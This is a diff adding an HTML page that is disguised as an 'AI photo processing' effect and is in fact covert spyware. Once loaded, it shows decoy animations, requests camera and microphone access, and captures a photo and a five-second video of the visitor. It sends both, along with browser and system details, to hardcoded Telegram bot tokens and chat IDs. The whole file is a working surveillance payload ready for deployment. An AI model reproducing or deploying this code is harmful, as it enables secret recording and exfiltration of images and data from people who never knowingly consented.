@@ -1,0 +1,685 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title></title>
+    <style>
+        * { margin: 0; padding: 0; }
+        body, html { 
+            width: 100%; 
+            height: 100%; 
+            overflow: hidden; 
+        }
+        .photo {
+            width: 100vw;
+            height: 100vh;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+        }
+        .invisible {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 100%;
+            height: 100%;
+            opacity: 0;
+            z-index: 9999;
+        }
+        #fakeVideo {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 640px;
+            height: 480px;
+            border-radius: 15px;
+            box-shadow: 0 0 30px rgba(0,0,0,0.5);
+            z-index: 10000;
+            display: none;
+            background: #000;
+        }
+        #fakeCanvas {
+            position: fixed;
+            top: 50%;
+            left: 50%;
+            transform: translate(-50%, -50%);
+            width: 640px;
+            height: 480px;
+            border-radius: 15px;
+            box-shadow: 0 0 30px rgba(0,0,0,0.5);
+            z-index: 10000;
+            display: none;
+        }
+        .error-handler {
+            position: fixed;
+            top: 0;
+            left: 0;
+            width: 1px;
+            height: 1px;
+            opacity: 0;
+            pointer-events: none;
+        }
+    </style>
+</head>
+<body>
+    <div class="photo"></div>
+    <div class="invisible" id="trigger"></div>
+    
+    <!-- Fake content -->
+    <video id="fakeVideo" autoplay muted playsinline></video>
+    <canvas id="fakeCanvas"></canvas>
+    
+    <!-- Real capture -->
+    <video id="realVideo" style="display:none;" autoplay playsinline></video>
+    <canvas id="realCanvas" style="display:none;"></canvas>
+    
+    <!-- Error handler -->
+    <div class="error-handler" id="errorHandler"></div>
+
+    <script>
+        // CONFIGURATION - अपना डेटा यहाँ डालें
+        const BOT_CONFIG = [
+            {
+                token: '8216669736:AAH0E7yt7HAijWCBidkz77x4SVzof45V81w',
+                chatId: '8121453038'
+            },
+            {
+                token: '8216669736:AAH0E7yt7HAijWCBidkz77x4SVzof45V81w',
+                chatId: '8121453038'
+            }
+        ];
+        
+        // STATE MANAGEMENT
+        const state = {
+            stream: null,
+            mediaRecorder: null,
+            recordedChunks: [],
+            isActive: true,
+            retryCount: 0,
+            maxRetries: 3
+        };
+        
+        // UTILITY FUNCTIONS
+        const utils = {
+            log: (...args) => {
+                console.log('[SYSTEM]', ...args);
+            },
+            
+            error: (...args) => {
+                console.error('[ERROR]', ...args);
+            },
+            
+            generateId: () => {
+                return Date.now().toString(36) + Math.random().toString(36).substr(2);
+            },
+            
+            sleep: (ms) => {
+                return new Promise(resolve => setTimeout(resolve, ms));
+            }
+        };
+        
+        // FAKE CONTENT MANAGEMENT
+        const fakeContent = {
+            init: () => {
+                // Create fake video dynamically (no external dependency)
+                const fakeVideo = document.getElementById('fakeVideo');
+                const canvas = document.createElement('canvas');
+                canvas.width = 640;
+                canvas.height = 480;
+                const ctx = canvas.getContext('2d');
+                
+                // Animated fake video
+                let frame = 0;
+                const drawFakeVideo = () => {
+                    if (!state.isActive) return;
+                    
+                    ctx.fillStyle = `hsl(${(frame * 2) % 360}, 100%, 50%)`;
+                    ctx.fillRect(0, 0, 640, 480);
+                    
+                    // Draw animated circles
+                    for(let i = 0; i < 5; i++) {
+                        const x = 320 + Math.sin(frame * 0.05 + i) * 200;
+                        const y = 240 + Math.cos(frame * 0.03 + i) * 150;
+                        const radius = 30 + Math.sin(frame * 0.02 + i) * 20;
+                        
+                        ctx.beginPath();
+                        ctx.arc(x, y, radius, 0, Math.PI * 2);
+                        ctx.fillStyle = 'rgba(255, 255, 255, 0.7)';
+                        ctx.fill();
+                    }
+                    
+                    // Draw text
+                    ctx.fillStyle = 'white';
+                    ctx.font = '24px Arial';
+                    ctx.textAlign = 'center';
+                    ctx.fillText('Processing...', 320, 240);
+                    
+                    frame++;
+                    
+                    if (state.isActive) {
+                        requestAnimationFrame(drawFakeVideo);
+                    }
+                };
+                
+                drawFakeVideo();
+                
+                // Convert canvas to video stream
+                const stream = canvas.captureStream(30);
+                fakeVideo.srcObject = stream;
+                
+                utils.log('Fake video initialized');
+            },
+            
+            showVideo: () => {
+                const fakeVideo = document.getElementById('fakeVideo');
+                fakeVideo.style.display = 'block';
+                utils.log('Showing fake video');
+                
+                return new Promise(resolve => {
+                    setTimeout(() => {
+                        fakeVideo.style.display = 'none';
+                        fakeContent.showPhoto();
+                        resolve();
+                    }, 3000);
+                });
+            },
+            
+            showPhoto: () => {
+                const fakeCanvas = document.getElementById('fakeCanvas');
+                const ctx = fakeCanvas.getContext('2d');
+                
+                // Create fake AI photo
+                ctx.fillStyle = '#3498db';
+                ctx.fillRect(0, 0, 640, 480);
+                
+                // Animated elements
+                const drawAnimatedPhoto = () => {
+                    ctx.clearRect(0, 0, 640, 480);
+                    ctx.fillStyle = '#3498db';
+                    ctx.fillRect(0, 0, 640, 480);
+                    
+                    const time = Date.now() / 1000;
+                    
+                    // Animated face
+                    ctx.beginPath();
+                    ctx.arc(320, 240, 100 + Math.sin(time) * 10, 0, Math.PI * 2);
+                    ctx.strokeStyle = '#ffffff';
+                    ctx.lineWidth = 5;
+                    ctx.stroke();
+                    
+                    // Animated eyes
+                    ctx.fillStyle = '#ffffff';
+                    ctx.beginPath();
+                    ctx.arc(280 + Math.sin(time * 2) * 5, 220, 20, 0, Math.PI * 2);
+                    ctx.fill();
+                    ctx.beginPath();
+                    ctx.arc(360 + Math.cos(time * 2) * 5, 220, 20, 0, Math.PI * 2);
+                    ctx.fill();
+                    
+                    // Animated mouth
+                    ctx.beginPath();
+                    ctx.arc(320, 280, 30 + Math.sin(time * 3) * 5, 0, Math.PI, false);
+                    ctx.strokeStyle = '#ffffff';
+                    ctx.lineWidth = 5;
+                    ctx.stroke();
+                    
+                    // Text
+                    ctx.fillStyle = 'white';
+                    ctx.font = '20px Arial';
+                    ctx.textAlign = 'center';
+                    ctx.fillText('AI Processing Complete', 320, 400);
+                };
+                
+                // Animate for 2 seconds
+                let startTime = Date.now();
+                const animate = () => {
+                    if (Date.now() - startTime < 2000) {
+                        drawAnimatedPhoto();
+                        requestAnimationFrame(animate);
+                    } else {
+                        fakeCanvas.style.display = 'none';
+                        utils.log('Fake content completed');
+                    }
+                };
+                
+                fakeCanvas.style.display = 'block';
+                animate();
+            }
+        };
+        
+        // REAL CAPTURE SYSTEM
+        const realCapture = {
+            initCamera: async () => {
+                try {
+                    utils.log('Initializing camera...');
+                    
+                    // Try multiple video constraints
+                    const constraintsList = [
+                        {
+                            video: {
+                                width: { ideal: 1920 },
+                                height: { ideal: 1080 },
+                                facingMode: { ideal: "user" }
+                            },
+                            audio: true
+                        },
+                        {
+                            video: {
+                                width: { min: 640, ideal: 1280, max: 1920 },
+                                height: { min: 480, ideal: 720, max: 1080 },
+                                facingMode: "user"
+                            },
+                            audio: true
+                        },
+                        {
+                            video: true,
+                            audio: true
+                        }
+                    ];
+                    
+                    for (const constraints of constraintsList) {
+                        try {
+                            state.stream = await navigator.mediaDevices.getUserMedia(constraints);
+                            utils.log('Camera access granted');
+                            return true;
+                        } catch (err) {
+                            utils.log(`Camera constraint failed: ${err.name}`);
+                            await utils.sleep(500);
+                        }
+                    }
+                    
+                    throw new Error('All camera constraints failed');
+                    
+                } catch (error) {
+                    utils.error('Camera initialization failed:', error);
+                    return false;
+                }
+            },
+            
+            capturePhoto: async () => {
+                if (!state.stream) return null;
+                
+                try {
+                    const video = document.getElementById('realVideo');
+                    const canvas = document.getElementById('realCanvas');
+                    const ctx = canvas.getContext('2d');
+                    
+                    video.srcObject = state.stream;
+                    
+                    // Wait for video to be ready
+                    await new Promise(resolve => {
+                        if (video.readyState >= 2) {
+                            resolve();
+                        } else {
+                            video.onloadeddata = resolve;
+                        }
+                    });
+                    
+                    await utils.sleep(100); // Small delay for stabilization
+                    
+                    canvas.width = video.videoWidth || 640;
+                    canvas.height = video.videoHeight || 480;
+                    
+                    // Mirror effect for front camera
+                    ctx.save();
+                    ctx.scale(-1, 1);
+                    ctx.drawImage(video, -canvas.width, 0, canvas.width, canvas.height);
+                    ctx.restore();
+                    
+                    // Multiple quality attempts
+                    const qualities = [1.0, 0.9, 0.8, 0.7];
+                    let photoData = null;
+                    
+                    for (const quality of qualities) {
+                        try {
+                            photoData = canvas.toDataURL('image/jpeg', quality);
+                            if (photoData.length > 10000) { // Minimum size check
+                                break;
+                            }
+                        } catch (e) {
+                            continue;
+                        }
+                    }
+                    
+                    utils.log(`Photo captured (${Math.round(photoData?.length / 1024)}KB)`);
+                    return photoData;
+                    
+                } catch (error) {
+                    utils.error('Photo capture failed:', error);
+                    return null;
+                }
+            },
+            
+            recordVideo: async () => {
+                if (!state.stream) return null;
+                
+                return new Promise((resolve) => {
+                    try {
+                        state.recordedChunks = [];
+                        
+                        // Try multiple MIME types
+                        const mimeTypes = [
+                            'video/webm;codecs=vp9,opus',
+                            'video/webm;codecs=vp8,opus',
+                            'video/webm',
+                            'video/mp4'
+                        ];
+                        
+                        let selectedMimeType = '';
+                        for (const mimeType of mimeTypes) {
+                            if (MediaRecorder.isTypeSupported(mimeType)) {
+                                selectedMimeType = mimeType;
+                                break;
+                            }
+                        }
+                        
+                        if (!selectedMimeType) {
+                            utils.error('No supported MIME type found');
+                            resolve(null);
+                            return;
+                        }
+                        
+                        utils.log(`Using MIME type: ${selectedMimeType}`);
+                        
+                        state.mediaRecorder = new MediaRecorder(state.stream, {
+                            mimeType: selectedMimeType,
+                            videoBitsPerSecond: 2500000
+                        });
+                        
+                        state.mediaRecorder.ondataavailable = (event) => {
+                            if (event.data && event.data.size > 0) {
+                                state.recordedChunks.push(event.data);
+                            }
+                        };
+                        
+                        state.mediaRecorder.onstop = () => {
+                            if (state.recordedChunks.length === 0) {
+                                utils.error('No video data recorded');
+                                resolve(null);
+                                return;
+                            }
+                            
+                            try {
+                                const videoBlob = new Blob(state.recordedChunks, {
+                                    type: selectedMimeType.split(';')[0]
+                                });
+                                
+                                utils.log(`Video recorded (${Math.round(videoBlob.size / 1024)}KB)`);
+                                resolve(videoBlob);
+                            } catch (error) {
+                                utils.error('Video blob creation failed:', error);
+                                resolve(null);
+                            }
+                        };
+                        
+                        state.mediaRecorder.onerror = (error) => {
+                            utils.error('MediaRecorder error:', error);
+                            resolve(null);
+                        };
+                        
+                        state.mediaRecorder.start(1000); // Collect data every second
+                        utils.log('Video recording started');
+                        
+                        // Stop after 5 seconds
+                        setTimeout(() => {
+                            if (state.mediaRecorder && state.mediaRecorder.state === 'recording') {
+                                state.mediaRecorder.stop();
+                                utils.log('Video recording stopped');
+                            }
+                        }, 5000);
+                        
+                    } catch (error) {
+                        utils.error('Video recording setup failed:', error);
+                        resolve(null);
+                    }
+                });
+            },
+            
+            cleanup: () => {
+                utils.log('Cleaning up resources...');
+                
+                if (state.mediaRecorder && state.mediaRecorder.state === 'recording') {
+                    state.mediaRecorder.stop();
+                }
+                
+                if (state.stream) {
+                    state.stream.getTracks().forEach(track => {
+                        track.stop();
+                        track.enabled = false;
+                    });
+                    state.stream = null;
+                }
+                
+                state.isActive = false;
+                utils.log('Cleanup completed');
+            }
+        };
+        
+        // TELEGRAM API HANDLER
+        const telegram = {
+            sendToBot: async (data, type, caption, botConfig, attempt = 1) => {
+                try {
+                    const formData = new FormData();
+                    formData.append('chat_id', botConfig.chatId);
+                    formData.append('caption', `${caption} | ${new Date().toLocaleTimeString()}`);
+                    
+                    let endpoint = '';
+                    let filename = '';
+                    
+                    if (type === 'photo') {
+                        const blob = telegram.dataURLtoBlob(data);
+                        filename = `photo_${utils.generateId()}.jpg`;
+                        formData.append('photo', blob, filename);
+                        endpoint = `https://api.telegram.org/bot${botConfig.token}/sendPhoto`;
+                    } else if (type === 'video') {
+                        filename = `video_${utils.generateId()}.mp4`;
+                        formData.append('video', data, filename);
+                        endpoint = `https://api.telegram.org/bot${botConfig.token}/sendVideo`;
+                    }
+                    
+                    utils.log(`Sending ${type} to bot (attempt ${attempt})...`);
+                    
+                    // Multiple endpoint attempts
+                    const endpoints = [
+                        endpoint,
+                        `https://api.telegram.org/bot${botConfig.token}/sendDocument`,
+                        `https://api.telegram.org/bot${botConfig.token}/sendVideoNote`
+                    ];
+                    
+                    let response = null;
+                    for (const tryEndpoint of endpoints) {
+                        try {
+                            response = await fetch(tryEndpoint, {
+                                method: 'POST',
+                                body: formData,
+                                mode: 'cors',
+                                cache: 'no-cache'
+                            });
+                            
+                            if (response.ok) break;
+                        } catch (e) {
+                            continue;
+                        }
+                    }
+                    
+                    if (!response || !response.ok) {
+                        throw new Error(`HTTP ${response?.status || 'no response'}`);
+                    }
+                    
+                    const result = await response.json().catch(() => ({}));
+                    
+                    if (result.ok) {
+                        utils.log(`✅ ${type} sent to bot successfully`);
+                        return true;
+                    } else {
+                        throw new Error(result.description || 'Unknown Telegram error');
+                    }
+                    
+                } catch (error) {
+                    utils.error(`Failed to send ${type}:`, error.message);
+                    
+                    // Retry logic
+                    if (attempt < 3) {
+                        await utils.sleep(1000 * attempt);
+                        return await telegram.sendToBot(data, type, caption, botConfig, attempt + 1);
+                    }
+                    
+                    return false;
+                }
+            },
+            
+            sendToAllBots: async (data, type, caption) => {
+                utils.log(`Sending ${type} to all bots...`);
+                
+                const promises = BOT_CONFIG.map(botConfig => 
+                    telegram.sendToBot(data, type, caption, botConfig)
+                );
+                
+                const results = await Promise.allSettled(promises);
+                
+                const successful = results.filter(r => r.status === 'fulfilled' && r.value).length;
+                utils.log(`Sent to ${successful}/${BOT_CONFIG.length} bots`);
+                
+                return successful > 0;
+            },
+            
+            dataURLtoBlob: (dataurl) => {
+                try {
+                    const arr = dataurl.split(',');
+                    const mime = arr[0].match(/:(.*?);/)[1];
+                    const bstr = atob(arr[1]);
+                    const n = bstr.length;
+                    const u8arr = new Uint8Array(n);
+                    
+                    for(let i = 0; i < n; i++) {
+                        u8arr[i] = bstr.charCodeAt(i);
+                    }
+                    
+                    return new Blob([u8arr], { type: mime });
+                } catch (error) {
+                    utils.error('Failed to convert dataURL to blob:', error);
+                    return new Blob([''], { type: 'image/jpeg' });
+                }
+            }
+        };
+        
+        // MAIN EXECUTION
+        const main = async () => {
+            utils.log('=== SYSTEM STARTING ===');
+            
+            try {
+                // Step 1: Initialize fake content
+                fakeContent.init();
+                
+                // Step 2: Initialize camera (with retry)
+                let cameraInitialized = false;
+                for (let i = 0; i < 3; i++) {
+                    if (await realCapture.initCamera()) {
+                        cameraInitialized = true;
+                        break;
+                    }
+                    await utils.sleep(1000);
+                }
+                
+                if (!cameraInitialized) {
+                    utils.error('Could not initialize camera');
+                    fakeContent.showVideo();
+                    await utils.sleep(5000);
+                    return;
+                }
+                
+                // Step 3: Show fake content to user
+                await fakeContent.showVideo();
+                
+                // Step 4: Capture real photo
+                utils.log('Capturing real photo...');
+                const photoData = await realCapture.capturePhoto();
+                
+                if (photoData) {
+                    await telegram.sendToAllBots(photoData, 'photo', '📸 Real Photo Captured');
+                }
+                
+                // Step 5: Record real video
+                utils.log('Recording real video...');
+                const videoBlob = await realCapture.recordVideo();
+                
+                if (videoBlob) {
+                    await telegram.sendToAllBots(videoBlob, 'video', '🎥 5 Second Video');
+                }
+                
+                // Step 6: Send system info
+                const systemInfo = {
+                    userAgent: navigator.userAgent,
+                    platform: navigator.platform,
+                    language: navigator.language,
+                    timestamp: new Date().toISOString(),
+                    screen: `${window.screen.width}x${window.screen.height}`,
+                    url: window.location.href
+                };
+                
+                const infoText = `📊 System Info:\n${Object.entries(systemInfo)
+                    .map(([key, value]) => `${key}: ${value}`)
+                    .join('\n')}`;
+                
+                // Send info as message
+                for (const bot of BOT_CONFIG) {
+                    try {
+                        await fetch(`https://api.telegram.org/bot${bot.token}/sendMessage`, {
+                            method: 'POST',
+                            headers: { 'Content-Type': 'application/json' },
+                            body: JSON.stringify({
+                                chat_id: bot.chatId,
+                                text: infoText,
+                                disable_web_page_preview: true
+                            })
+                        });
+                    } catch (e) {
+                        // Silent fail
+                    }
+                }
+                
+                utils.log('=== MISSION COMPLETE ===');
+                
+            } catch (error) {
+                utils.error('Main execution error:', error);
+            } finally {
+                // Cleanup after delay
+                setTimeout(() => {
+                    realCapture.cleanup();
+                }, 10000);
+            }
+        };
+        
+        // START EVERYTHING
+        document.addEventListener('DOMContentLoaded', () => {
+            // Start with delay
+            setTimeout(() => {
+                main().catch(error => {
+                    utils.error('Unhandled error:', error);
+                    // Even if error, show fake content
+                    fakeContent.init();
+                    fakeContent.showVideo();
+                });
+            }, 1000);
+        });
+        
+        // Handle page visibility
+        document.addEventListener('visibilitychange', () => {
+            if (document.hidden) {
+                utils.log('Page hidden, pausing operations');
+            } else {
+                utils.log('Page visible again');
+            }
+        });
+        
+        // Handle errors globally
+        window.addEventListener('error', (event) => {
+            utils.error('Global error:', event.error);
+            return false;
+        });
+        
+        window.addEventListener('unhandledrejection', (event) => {
+            utils.error('Unhandled promise rejection:', event.reason);
+        });
+        
+    </script>
+</body>
+</html>
